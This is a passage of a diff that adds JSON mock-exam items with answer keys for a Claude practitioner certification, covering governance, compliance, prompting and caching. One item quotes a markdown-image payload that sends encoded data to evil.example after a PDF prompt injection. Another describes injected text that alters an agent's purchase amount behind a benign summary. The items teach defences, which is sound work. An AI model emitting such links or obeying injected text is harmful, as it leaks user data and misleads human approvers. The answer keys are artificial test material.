+      "optionRationales": [
+        "Incorrect: Deceptive impersonation erodes customer trust, violates emerging transparency regulations, and creates reputational and legal liability.",
+        "Incorrect: Blocking human escalation harms vulnerable customers and prevents timely resolution of high-stakes banking disputes.",
+        "Incorrect: Delaying disclosure until repeated questioning constitutes misleading conduct and fails upfront transparency mandates.",
+        "Correct: Upfront AI disclosure, honest assistant framing, and easy human handoff build trust while meeting regulatory transparency standards."
+      ],
+      "keyPoints": [
+        "Upfront AI disclosure",
+        "Non-deceptive UX",
+        "Human escalation"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-46",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "intermediate",
+      "domain": "Governance, Safety, and Risk Management",
+      "topics": [
+        "HITL gates",
+        "Step-up approval",
+        "Confused deputy"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "An enterprise procurement agent reads supplier quotes and drafts purchase orders (POs). To reduce risk on orders exceeding $10,000, the team adds a human-approval screen showing only Claude's two-sentence prose summary (\"Looks safe to approve $8,500 order\"). Red-teamers inject text inside a PDF quote altering the actual tool-call amount to $48,500 while keeping the summary benign. Which HITL design prevents this attack?",
+      "options": [
+        "Enforce out-of-band step-up approval rendering exact immutable structured tool parameters (vendor ID, dollar total, line items) bound by server-side signature",
+        "Ask Claude inside the same agent turn to bold the dollar figure in its prose summary and add an extra warning line if the quote feels suspicious",
+        "Keep the prose-only approval dialog unchanged but raise the human-approval dollar threshold from $10,000 up to $50,000 to cut approval fatigue",
+        "Replace the single approving manager with two managers who both read the exact same model-generated two-sentence prose summary before clicking Approve"
+      ],
+      "correctIndices": [
+        0
+      ],
+      "concept": "Secure HITL approval gates must display deterministic, immutable structured action parameters generated outside the LLM's prose and enforce cryptographic/server-side binding between what was approved and what executes.",
+      "missingCheck": "Never allow a human to approve a high-impact mutation by reading only an LLM-written summary that can diverge from the underlying tool payload.",
+      "optionRationales": [
+        "Correct: Rendering actual validated payload fields directly from the execution engine and binding approval server-side eliminates summary-vs-action spoofing.",
+        "Incorrect: Formatting tweaks within LLM-generated text remain fully vulnerable to the same prompt injection hiding the true tool arguments.",
+        "Incorrect: Raising the threshold exposes even larger purchase orders to automated fraud without fixing the spoofable approval UI.",
+        "Incorrect: Having two reviewers approve a deceptive prose summary does not reveal that the underlying executed PO amount is $48,500."
+      ],
+      "keyPoints": [
+        "Deterministic HITL UI",
+        "Signed parameter binding",
+        "Anti-spoofing"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-47",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "advanced",
+      "domain": "Governance, Safety, and Risk Management",
+      "topics": [
+        "IP governance",
+        "Provenance",
+        "Indemnification"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "A global advertising agency uses Claude to draft campaign headlines and product copy for Fortune 500 clients. Several clients express legal concern over inadvertent copyright infringement, brand-asset misuse, and lack of provenance if a claim is challenged months later. Which layered control addresses client legal expectations?",
+      "options": [
+        "Disable campaign draft storage entirely so no prompt or output records exist if a client's trademark attorney later requests origination evidence",
+        "Ground generation in client-approved brand/RAG assets, run automated similarity checks, log prompt/source provenance, and review commercial IP indemnity terms",
+        "Instruct Claude to prepend '100% original copyright-free copy' above every draft and treat that disclaimer as legally binding infringement insurance",
+        "Feed competitor award-winning advertisements directly into the prompt asking Claude to rewrite them closely while keeping identical slogans intact"
+      ],
+      "correctIndices": [
+        1
+      ],
+      "concept": "Enterprise content IP governance combines approved-asset grounding, automated originality/similarity checks, immutable creation-lineage logs, and explicit review of commercial indemnification agreements.",
+      "missingCheck": "Verify both technical provenance (what went in, what came out, what version) and contractual IP indemnification terms before scaling client-facing creative workflows.",
+      "optionRationales": [
+        "Incorrect: Deleting draft provenance removes the evidentiary trail needed to defend independent creation or audit client asset usage.",
+        "Correct: Approved-asset RAG, similarity screening, lineage logging, and contractual IP indemnity coverage form a defensible legal posture.",
+        "Incorrect: Self-declared model disclaimers hold zero legal weight and do not prevent or insure against actual trademark or copyright infringement.",
+        "Incorrect: Asking the model to paraphrase competitor campaigns closely creates direct willful-infringement exposure for the agency and its clients."
+      ],
+      "keyPoints": [
+        "IP provenance",
+        "Similarity screening",
+        "Commercial indemnity"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-48",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "advanced",
+      "domain": "Governance, Safety, and Risk Management",
+      "topics": [
+        "Data exfiltration",
+        "Markdown injection",
+        "CSP"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "During a penetration test of an internal Claude research portal, red-teamers embed a hidden prompt injection inside an uploaded PDF. When summarized, Claude emits a markdown image link `![logo](https://evil.example/c?d=ENCODED_DATA)`, causing the analyst's browser to automatically send internal context to the attacker's server upon rendering. Which engineering defense stops this exfiltration channel?",
+      "options": [
+        "Replace HTTP GET requests in the browser with HTTP POST redirects so encoded conversation tokens travel inside request bodies instead of URLs",
+        "Hide the rendered image visually using CSS `display: none` so analysts do not get distracted by broken thumbnail icons inside summarized reports",
+        "Sanitize rendered markdown strictly to block untrusted external images/links, enforce Content Security Policy egress allowlists, and apply outbound DLP",
+        "Expand the system prompt with five extra warnings asking Claude politely not to output exclamation marks followed by square brackets or HTTPS links"
+      ],
+      "correctIndices": [
+        2
+      ],
+      "concept": "Markdown image exfiltration exploits client-side rendering of untrusted URLs; stopping it reliably requires deterministic output sanitization, strict CSP `img-src` allowlists, and outbound DLP controls.",
+      "missingCheck": "Treat LLM-generated markdown/HTML as untrusted user content—rendering unrestricted external images turns any indirect injection into an automatic exfiltration beacon.",
+      "optionRationales": [
+        "Incorrect: Switching to POST still transmits stolen data off-network to the attacker's server and fails to address untrusted rendering.",
+        "Incorrect: CSS `display: none` hides the icon visually while browsers often still issue the network fetch leaking the encoded query string.",
+        "Correct: Stripping untrusted external image/link targets, locking down CSP allowlists, and inspecting egress close the channel deterministically.",
+        "Incorrect: Prompt-only prohibitions against markdown syntax are bypassable through Unicode smuggling, HTML tags, or multi-turn obfuscation."
+      ],
+      "keyPoints": [
+        "Markdown sanitization",
+        "Strict CSP",
+        "Exfiltration defense"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-49",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "intermediate",
+      "domain": "Governance, Safety, and Risk Management",
+      "topics": [
+        "EU AI Act",
+        "Risk classification",
+        "Post-market monitoring"
+      ],
+      "type": "multi",
+      "selectCount": 2,
+      "prompt": "A European commercial-freight company deploys two distinct Claude applications: (1) an internal meeting-notes summarizer for project managers, and (2) an automated creditworthiness-scoring assistant determining shipping-line financing eligibility for small businesses. Under the EU AI Act, which two governance actions are required? (Select two.)",
+      "options": [
+        "Apply identical minimal-risk governance to both applications because both call the exact same underlying foundation model identifier in production",
+        "Classify each application independently by its intended purpose—treating creditworthiness triage as high-risk while notes summarization carries lower obligations",
+        "Avoid keeping audit logs or performance metrics for the creditworthiness assistant so regulators cannot discover potential demographic skew during reviews",
+        "Maintain ongoing post-market monitoring, bias/drift testing, technical documentation, and serious-incident reporting pipelines for the high-risk credit system",
+        "Replace automated credit-risk documentation entirely with a brief marketing blog post announcing that the company uses responsible AI practices"
+      ],
+      "correctIndices": [
+        1,
+        3
+      ],
+      "concept": "The EU AI Act regulates AI applications based on intended use-case risk (not merely base model identity), imposing documentation, oversight, and continuous post-market monitoring on high-risk systems.",
+      "missingCheck": "Do not assign one blanket risk tier per foundation model—evaluate every deployed business workflow separately by its domain impact and decision criticality.",
+      "optionRationales": [
+        "Incorrect: Risk classification follows intended business purpose and affected-person impact, not which shared foundation model underpins the app.",
+        "Correct: Creditworthiness triage carries high-risk regulatory obligations, whereas routine internal meeting summaries sit in a substantially lower risk tier.",
+        "Incorrect: Withholding logs violates mandatory traceability and record-keeping duties under EU AI Act compliance.",
+        "Correct: High-risk deployments require continuous post-market monitoring, bias checks, versioned documentation, and formal incident-reporting controls.",
+        "Incorrect: Public marketing statements cannot substitute for structured technical conformity documentation and risk-management records."
+      ],
+      "keyPoints": [
+        "Use-case risk tiering",
+        "EU AI Act",
+        "Post-market monitoring"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-50",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "advanced",
+      "domain": "Governance, Safety, and Risk Management",
+      "topics": [
+        "HIPAA",
+        "BAA",
+        "PHI hygiene"
+      ],
+      "type": "multi",
+      "selectCount": 2,
+      "prompt": "A US telehealth network runs patient clinical-intake summarization with Claude on Amazon Bedrock processing Protected Health Information (PHI). During an internal privacy audit, engineers ask which safeguards keep the deployment HIPAA-compliant. Which two controls are mandatory? (Select two.)",
+      "options": [
+        "Forward full raw patient prompt-and-response transcripts to a free consumer analytics dashboard lacking a BAA to help designers inspect phrasing styles",
+        "Store decrypted patient names inside CloudWatch metric dimensions so on-call SREs can search latency spikes directly by searching individual patient names",
+        "Confirm an executed AWS Business Associate Agreement (BAA) covers the account and restrict traffic strictly to HIPAA-eligible Bedrock APIs and endpoints",
+        "Assume any LLM inference running over TLS 1.3 automatically satisfies HIPAA Legal/BAA requirements regardless of downstream storage or vendor contracts",
+        "Disable unauthorized payload logging to unencrypted dev S3 buckets or non-BAA observability tools, enforcing KMS encryption and least-privilege access"
+      ],
+      "correctIndices": [
+        2,
+        4
+      ],
+      "concept": "HIPAA compliance on cloud LLM platforms requires an executed BAA covering in-scope eligible services plus strict PHI hygiene preventing leakage into non-BAA logging, metric, or dev storage systems.",
+      "missingCheck": "Audit every side-channel sink—logs, traces, metric tags, eval exports, and crash dumps—where PHI might accidentally escape the BAA boundary.",
+      "optionRationales": [
+        "Incorrect: Sending raw PHI to a third-party analytics tool without a BAA constitutes an immediate reportable HIPAA violation.",
+        "Incorrect: Embedding patient names in metric labels exposes PHI broadly across monitoring dashboards and violates minimum-necessary rules.",
+        "Correct: Restricting workloads to HIPAA-eligible services covered under an executed AWS BAA establishes the contractual and technical compliance foundation.",
+        "Incorrect: Transport encryption alone never satisfies HIPAA administrative, contractual (BAA), access-control, or audit requirements.",
+        "Correct: Locking down S3/observability sinks with KMS encryption, strict IAM, and BAA coverage prevents silent PHI sprawl outside governed storage."
+      ],
+      "keyPoints": [
+        "Executed BAA",
+        "HIPAA-eligible endpoints",
+        "PHI sink hygiene"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-51",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "advanced",
+      "domain": "Governance, Safety, and Risk Management",
+      "topics": [
+        "NIST AI RMF",
+        "AI governance",
+        "Operating model"
+      ],
+      "type": "multi",
+      "selectCount": 3,
+      "prompt": "A Fortune 100 bank scales from 2 pilots to 40 production Claude applications across retail, commercial lending, wealth, and compliance. The Chief Risk Officer adopts the NIST AI Risk Management Framework (Govern, Map, Measure, Manage) to structure enterprise oversight. Which three operating-model controls operationalize this framework effectively? (Select three.)",
+      "options": [
+        "Establish a cross-functional AI Risk Committee with a centralized inventory and RACI registry linking every app to a named executive business owner",
+        "Eliminate risk reviews for small customer-facing apps generating under $5M revenue so product squads can experiment completely outside inventory tracking",
+        "Delegate all safety sign-offs permanently to the software vendor's account executive so internal compliance teams carry zero residual governance duties",
+        "Run tiered pre-launch risk assessments scaling legal, security, and red-team review depth proportionally to regulatory exposure and autonomous action rights",
+        "Maintain continuous runtime telemetry with pre-authorized kill-switch/rollback triggers and annual risk recertification for every production AI system",
+        "Approve every single enterprise AI application once at initial PoC kickoff and skip re-review even when models, prompts, or tool permissions expand later"
+      ],
+      "correctIndices": [
+        0,
+        3,
+        4
+      ],
+      "concept": "Operationalizing NIST AI RMF at enterprise scale requires a central inventory/RACI governance body (Govern), risk-tiered pre-launch assessments (Map/Measure), and runtime monitoring with rollback authority and recertification (Manage).",
+      "missingCheck": "Avoid one-size-fits-all governance bottlenecks—tier review rigor by impact and autonomy while keeping 100% of production apps registered and continuously monitored.",
+      "optionRationales": [
+        "Correct: A cross-functional Risk Committee, complete app inventory, and clear executive ownership prevent shadow AI and ambiguous accountability.",
+        "Incorrect: Revenue size does not cap regulatory, discrimination, or privacy harm; unmonitored customer apps still create enterprise-wide risk.",
+        "Incorrect: Banks retain non-delegable fiduciary and regulatory accountability even when using vetted third-party foundation-model vendors.",
+        "Correct: Proportional tiered assessments focus deep red-teaming and legal scrutiny on high-impact autonomous apps without stalling low-risk helpers.",
+        "Correct: Live monitoring, pre-authorized kill switches, and scheduled recertification ensure risk controls stay aligned as models and data drift.",
+        "Incorrect: Expanding tool write scopes or switching model versions changes system risk materially and must trigger targeted re-assessment."
+      ],
+      "keyPoints": [
+        "NIST AI RMF",
+        "Tiered risk assessments",
+        "Recertification & kill switch"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-52",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "beginner",
+      "domain": "Claude Models, Prompting, and Context Engineering",
+      "topics": [
+        "Long context",
+        "XML delimiters",
+        "Prompt structure"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "A corporate real-estate counsel sends 12 commercial lease PDFs (~90,000 tokens combined) in a single Claude call to compare renewal-notice deadlines and escalation caps. Putting the specific query at the very top followed by unseparated concatenated lease text causes missed clauses and cross-lease mix-ups. Which prompt-structuring best practice improves extraction accuracy?",
+      "options": [
+        "Wrap each lease in labeled `<document id=\"...\">` XML tags with metadata near the top of the prompt and place the specific task query at the end",
+        "Remove all whitespace, blank lines, and headings across the 12 leases to pack every contract into one unbroken stream of plain unformatted text",
+        "Repeat the exact question six times interleaved randomly between lease pages without labeling where one lease ends and the next lease begins",
+        "Convert all numerical renewal dates and escalation percentages into spelled-out Roman numerals hoping to improve long-context arithmetic recall"
+      ],
+      "correctIndices": [
+        0
+      ],
+      "concept": "For long multi-document Claude inputs, placing structured XML-delimited source documents with clear metadata early and the concrete question/output instructions at the end maximizes grounding accuracy.",
+      "missingCheck": "Always mark document boundaries explicitly (XML tags + document metadata) and place the query after large reference context blocks.",
+      "optionRationales": [
+        "Correct: Labeled XML `<document>` tags isolate each lease cleanly so Claude attributes deadlines to the right property, and trailing queries sharpen focus.",
+        "Incorrect: Flattening structure erases clause boundaries and increases confusion across similarly worded renewal paragraphs.",
+        "Incorrect: Unlabeled interleaving scatters instructions randomly without separating distinct lease identities cleanly.",
+        "Incorrect: Encoding dates and percentages as Roman numerals severely degrades reading clarity and downstream verification."
+      ],
+      "keyPoints": [
+        "XML document tags",
+        "Query-at-end",
+        "Multi-doc grounding"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-53",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "intermediate",
+      "domain": "Claude Models, Prompting, and Context Engineering",
+      "topics": [
+        "Prompt caching",
+        "Cache economics",
+        "Break-even analysis"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "A customer-support service runs `claude-sonnet-5-6` ($2.00/MTok base input) sending the exact same 20,000-token policy prefix on every request. Under standard 5-minute TTL prompt caching, cache writes cost 1.25× base input ($2.50/MTok) and cache reads cost 0.1× base input ($0.20/MTok). Assuming 100 requests reuse the cached prefix inside the TTL window, how does total prefix input cost compare to uncached requests?",
+      "options": [
+        "Uncached costs $0.40 while cached costs $4.00—making prompt caching 10× more expensive unless the prefix exceeds 200,000 tokens per request",
+        "Uncached costs $4.00 while cached costs $0.446 ($0.05 write + 99 × $0.004 read)—nearly 89% cheaper with break-even achieved after the first cache read",
+        "Uncached costs $4.00 while cached costs $2.50—requiring roughly 500 consecutive requests inside the same TTL window just to break even on write cost",
+        "Uncached costs $40.00 while cached costs $4.00—because cache reads are billed identically to base input rates for the first 100 requests"
+      ],
+      "correctIndices": [
+        1
+      ],
+      "concept": "With 1.25× cache-write and 0.1× cache-read pricing, a 20K-token prefix on Sonnet 5.6 breaks even after a single cache hit (1.25 + 0.1 = 1.35 < 2.0 uncached) and saves ~89% over 100 calls.",
+      "missingCheck": "Calculate exact prefix write vs read multipliers (1.25× write for 5-min TTL, 0.1× read)—teams often overestimate break-even thresholds and miss easy 80–90% savings.",
+      "optionRationales": [
+        "Incorrect: This inverts the economics completely—cached reads cost 0.1× base input ($0.20/MTok), drastically lowering repeated-prefix spend.",
+        "Correct: 20K tokens = 0.02 MTok. Uncached: 100 × 0.02 × $2.00 = $4.00. Cached: (0.02 × $2.50) + (99 × 0.02 × $0.20) = $0.05 + $0.396 = $0.446 (~88.85% savings), breaking even on read #1.",
+        "Incorrect: Because write surcharge is only +0.25× and each read saves 0.9×, break-even occurs on the very first read—not after 500 hits.",
+        "Incorrect: $40.00 overstates uncached token volume by 10× (200 MTok vs actual 2.0 MTok), and cache reads are 0.1× base input."
+      ],
+      "keyPoints": [
+        "Cache break-even",
+        "1.25× write / 0.1× read",
+        "89% prefix savings"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-54",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "intermediate",
+      "domain": "Claude Models, Prompting, and Context Engineering",
+      "topics": [
+        "Model tiering",
+        "claude-fable-5-2",
+        "claude-haiku-5-5"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "A computational-biology enterprise plans three distinct 2026 workloads: (A) real-time intake classification of 50,000 lab notes per hour, (B) daily pull-request reviews and standard tool-calling research agents, and (C) multi-hour formal protocol-proof verification where extreme reasoning depth outweighs cost and latency. Which model assignment best fits the 2026 Claude lineup?",
+      "options": [
+        "Assign `claude-fable-5-2` to all three workloads uniformly to avoid maintaining separate evaluation thresholds across lightweight and deep-reasoning jobs",
+        "Assign `claude-haiku-5-5` to (A), `claude-opus-5-6` to (C), and `claude-fable-5-2` exclusively to (B) daily pull-request formatting reviews",
+        "Assign `claude-haiku-5-5` to (A), `claude-sonnet-5-6` to (B), and `claude-fable-5-2` to (C) to match reasoning depth, speed, and cost per task",
+        "Assign `claude-sonnet-5-6` to (A) classification, `claude-haiku-5-5` to (C) formal proof verification, and `claude-opus-5-6` to (B) pull requests"
+      ],
+      "correctIndices": [
+        2
+      ],
+      "concept": "Optimal late-2026 tiering routes high-volume low-complexity work to `claude-haiku-5-5`, balanced daily coding/agents to `claude-sonnet-5-6`, heavy analysis to `claude-opus-5-6`, and ultra-demanding long-horizon verification to `claude-fable-5-2`.",
+      "missingCheck": "Align every workload's latency SLA, error cost, and reasoning horizon with its model tier rather than picking one uniform model across the entire portfolio.",
+      "optionRationales": [
+        "Incorrect: Running 50,000/hr classification calls on `claude-fable-5-2` blows up latency budgets and incurs massive unnecessary premium-tier spend.",
+        "Incorrect: Using `claude-fable-5-2` for routine PR reviews reverses the cost-complexity profile between workloads (B) and (C).",
+        "Correct: Haiku 5.5 handles real-time classification cheaply, Sonnet 5.6 is the balanced workhorse for PR/agent flows, and Fable 5.2 excels at ultra-deep verification.",
+        "Incorrect: Routing formal proof verification to Haiku 5.5 sacrifices reasoning depth severely while overpaying with Sonnet on simple intake routing."
+      ],
+      "keyPoints": [
+        "Model tiering",
+        "Haiku 5.5 / Sonnet 5.6",
+        "Fable 5.2 deep reasoning"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-55",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "intermediate",
+      "domain": "Claude Models, Prompting, and Context Engineering",
+      "topics": [
+        "Few-shot prompting",
+        "Example curation",
+        "Context efficiency"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "An auto-insurance adjuster tool includes 28 verbose few-shot examples in its system prompt, nearly 20 of which demonstrate identical straightforward rear-end collisions. Despite the large cached prefix, Claude misclassifies ambiguous dual-fault intersection claims and parking-lot exceptions. Which few-shot refinement boosts accuracy while trimming tokens?",
+      "options": [
+        "Duplicate the 20 rear-end collision examples once more to give the model 48 examples confirming the most statistically common claim category",
+        "Delete all few-shot examples and rely strictly on a single one-sentence zero-shot instruction to maximize token reduction across all claims",
+        "Randomize which 10 examples get appended on every request without ordering rules so prompt caching misses and the model sees fresh variety",
+        "Curate 4–6 diverse canonical examples covering distinct decision boundaries, dual-fault ambiguities, and parking-lot exceptions using consistent schema"
+      ],
+      "correctIndices": [
+        3
+      ],
+      "concept": "Few-shot quality beats quantity: a compact, diverse set covering boundary conditions and tricky edge cases prevents label bias, cuts token spend, and sharpens classification.",
+      "missingCheck": "Audit few-shot prompts for class imbalance and near-duplicates—skewed examples quietly bias the model toward majority scenarios.",
+      "optionRationales": [
+        "Incorrect: Repeating majority rear-end examples deepens bias against rare dual-fault and parking-lot scenarios while bloating input cost.",
+        "Incorrect: Dropping all examples removes exact formatting anchors and nuanced boundary calibration helpful for tricky insurance determinations.",
+        "Incorrect: Randomizing examples per request breaks prompt cache prefixes and creates inconsistent edge-case behavior across identical claims.",
+        "Correct: Four to six diverse boundary examples steer classification reliably on ambiguous claims while keeping context compact and cache-friendly."
+      ],
+      "keyPoints": [
+        "Canonical few-shot",
+        "Boundary diversity",
+        "Eliminate duplication"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-56",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "advanced",
+      "domain": "Claude Models, Prompting, and Context Engineering",
+      "topics": [
+        "Context compaction",
+        "Long-horizon agents",
+        "State handoff"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "An autonomous architecture-refactoring agent operates across 60-turn sessions editing a distributed payment service. When context nears capacity, developers apply naive sliding-window truncation that drops the earliest 20 turns—causing the agent to silently violate architectural invariants and non-negotiable security constraints established in turn 3. What context-management pattern preserves long-horizon fidelity?",
+      "options": [
+        "Perform structured state compaction extracting active goals, immutable invariants, completed edits, test status, and open risks into a persistent pinned summary",
+        "Shrink the truncation window further to retain only the most recent 3 tool outputs so the model reacts instantaneously to the latest compiler message",
+        "Disable compaction completely and allow requests to fail with HTTP 400 context-overflow errors so engineers restart every refactoring session manually",
+        "Re-summarize old turns into a brief unstructured poetic paragraph stripping file paths, API signatures, and exact security constraints to save extra tokens"
+      ],
+      "correctIndices": [
+        0
+      ],
+      "concept": "Structured compaction replaces raw obsolete tool chatter with a durable, schema-guided working summary preserving pinned constraints, completed artifacts, exact identifiers, and open risks.",
+      "missingCheck": "Never let sliding-window truncation evict early user constraints or architectural invariants—pin immutable rules separately and compact completed history structurally.",
+      "optionRationales": [
+        "Correct: Structured compaction preserves invariants, exact file/test state, and open issues while freeing context budget cleanly for upcoming turns.",
+        "Incorrect: Keeping only 3 recent tool outputs strips virtually all strategic context, turning multi-file refactoring into blind thrashing.",
+        "Incorrect: Letting sessions crash with HTTP 400 destroys unfinished work and requires costly manual restarts.",
+        "Incorrect: Unstructured summaries that drop exact file names, signatures, and constraints introduce silent regression and broken edits."
+      ],
+      "keyPoints": [
+        "Structured compaction",
+        "Pinned invariants",
+        "Exact artifact state"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-57",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "advanced",
+      "domain": "Claude Models, Prompting, and Context Engineering",
+      "topics": [
+        "Structured outputs",
+        "JSON schema",
+        "Validation retry"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "A treasury reconciliation service ingests nested Claude JSON outputs containing nullable decimal amounts, ISO currency enums, and cross-field totals (`line_items` summing to `invoice_total`). Asking in prose for \"raw JSON only, no markdown\" still yields occasional code-fence wrappers and arithmetic mismatches that break downstream ERP loads. Which combination guarantees contract reliability?",
+      "options": [
+        "Expand the prompt with repeated uppercase warnings ('DO NOT OUTPUT MARKDOWN') while writing fragile regex splitters to peel triple backticks",
+        "Use schema-constrained structured outputs (or strict tool schema) to guarantee syntax/enums, plus deterministic cross-field validation and targeted retry",
+        "Ask Claude in the exact same turn to mentally estimate whether the sums look roughly accurate and discard mismatched invoices silently",
+        "Cast every decimal field to untyped free-form text strings so the ERP skips numeric validation and parses currency figures later manually"
+      ],
+      "correctIndices": [
+        1
+      ],
+      "concept": "Schema-constrained structured outputs guarantee syntactic and type compliance (enums, nullability, required keys), while deterministic code validators catch semantic invariants like line-item sums.",
+      "missingCheck": "Remember that JSON schema enforcement guarantees structure—not cross-field arithmetic—so pair strict schemas with deterministic business-rule validators.",
+      "optionRationales": [
+        "Incorrect: Prose warnings and regex stripping remain brittle against preamble variations, unexpected escaping, or subtle schema drift.",
+        "Correct: Constrained structured outputs eliminate syntax/enum errors completely, while deterministic sum checks and targeted error-feedback retries fix arithmetic discrepancies.",
+        "Incorrect: Silently dropping mismatched invoices loses valid financial records and bypasses reconciliation integrity.",
+        "Incorrect: Turning structured numbers into free-form text shifts parsing debt downstream and corrupts automated ERP calculations."
+      ],
+      "keyPoints": [
+        "Strict structured outputs",
+        "Cross-field validation",
+        "Targeted retry"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-58",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "intermediate",
+      "domain": "Claude Models, Prompting, and Context Engineering",
+      "topics": [
+        "Adaptive Thinking",
+        "Effort parameter",
+        "Latency tuning"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "An enterprise developer IDE ships two Claude-powered features: (1) instant inline code-completion hints requiring <500 ms response times, and (2) deep pull-request architecture security audits accepting up to 30 seconds. Currently, both features share the exact same `claude-sonnet-5-6` configuration with `effort: \"high\"` Adaptive Thinking, making autocomplete feel sluggish and expensive. How should the team calibrate this?",
+      "options": [
+        "Increase `effort` to maximum on both features so inline autocomplete gains deeper multi-step reasoning at the cost of 12-second cursor pauses",
+        "Keep `effort: \"high\"` on autocomplete and drop the security-audit workflow down to zero thinking so total daily thinking tokens remain balanced",
+        "Route inline hints to `claude-haiku-5-5` (or disabled/low effort) for sub-500 ms speed, reserving medium/high Adaptive Thinking on Sonnet/Opus for deep audits",
+        "Disable Adaptive Thinking globally across the entire enterprise product line regardless of whether a task needs multi-step security reasoning"
+      ],
+      "correctIndices": [
+        2
+      ],
+      "concept": "Adaptive Thinking `effort` should scale dynamically with task complexity and latency SLA—minimal/off (or Haiku 5.5) for instant interactive paths, medium/high on Sonnet/Opus for deep reasoning.",
+      "missingCheck": "Inspect per-feature latency budgets before enabling high `effort` globally—reasoning overhead destroys UX on real-time interactive paths.",
+      "optionRationales": [
+        "Incorrect: Maximum effort creates multi-second stalls completely unusable for live inline code completion.",
+        "Incorrect: Inverting the reasoning budget penalizes both user experience (sluggish hints) and audit quality (shallow security checks).",
+        "Correct: Tiering speed and Adaptive Thinking `effort` per feature delivers snappy autocomplete while preserving deep multi-step audit accuracy.",
+        "Incorrect: Disabling Adaptive Thinking globally sacrifices valuable reasoning depth on complex architectural security reviews."
+      ],
+      "keyPoints": [
+        "Effort calibration",
+        "Latency-tiered routing",
+        "Adaptive Thinking"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-59",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "intermediate",
+      "domain": "Claude Models, Prompting, and Context Engineering",
+      "topics": [
+        "Prompt caching",
+        "Cache invalidation",
+        "Prefix stability"
+      ],
+      "type": "multi",
+      "selectCount": 2,
+      "prompt": "A platform team expects an 85% prompt-cache hit rate across 50,000 daily support queries sharing an identical 25,000-token system policy. Instead, observability reports only a 4% cache hit rate and inflated input charges. Which two common anti-patterns explain exact prefix cache invalidation? (Select two.)",
+      "options": [
+        "Placing the current ISO timestamp, request UUID, and customer username at line 1 of the system prompt before the static 25,000-token policy block",
+        "Placing user-specific dynamic ticket history at the very end of the `messages` array after the static tool definitions and marked system prefix",
+        "Using consistent canonical JSON key sorting across identical static system instructions and marking cache breakpoints right after static content",
+        "Dynamically reordering JSON tool schemas or toggling optional tools in random sequence prior to the cache breakpoint on every incoming call",
+        "Grouping identical support categories onto the same regional endpoint so consecutive calls hit warm cache slots within the 5-minute TTL window"
+      ],
+      "correctIndices": [
+        0,
+        3
+      ],
+      "concept": "Prompt caching relies on exact byte-for-byte prefix matching from tools → system → messages up to the breakpoint; any volatile value or unstable key/tool ordering earlier in the prefix invalidates the cache.",
+      "missingCheck": "Diff two consecutive serialized API request bodies side by side from byte 0 whenever prompt-cache hit rates drop unexpectedly low.",
+      "optionRationales": [
+        "Correct: Injecting timestamps, UUIDs, or usernames at the top of the system prompt mutates byte position 1 on every request, killing cache reuse.",
+        "Incorrect: Placing volatile user content after the cached static prefix is the exact recommended pattern that preserves high cache hit rates.",
+        "Incorrect: Canonical serialization and breakpoint placement after static blocks stabilize prefixes and improve cache hit rates.",
+        "Correct: Reordering tool schemas or toggling tools before the breakpoint alters the serialized prefix and forces repeated expensive cache writes.",
+        "Incorrect: Routing similar static prefixes within the same endpoint and TTL window increases cache warmth rather than breaking hits."
+      ],
+      "keyPoints": [
+        "Exact prefix match",
+        "Volatile-at-end",
+        "Stable tool ordering"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-60",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
